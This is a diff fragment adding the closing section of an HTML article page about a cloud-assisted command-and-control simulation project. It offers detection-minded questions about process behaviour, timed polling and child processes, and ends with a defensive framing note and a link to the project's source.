+        <p>I also learned not to judge a simulation only by whether an antivirus popup appeared. The better questions are: Which process made the request? Why did it poll on a timer? What child process did it create? Where did the result go? When those signals are combined, the behavior becomes much easier to explain.</p>
+
+        <blockquote>
+          <p>Use this project to learn how cloud-assisted command channels work, then use that understanding to build better monitoring and safer systems.</p>
+        </blockquote>
+
+        <p>Project source: <a href="https://github.com/NirvanaOn/SpotifyC2">github.com/NirvanaOn/SpotifyC2</a>.</p>
+      </div>
+    </article>
+  </div>
+</body>
+</html>
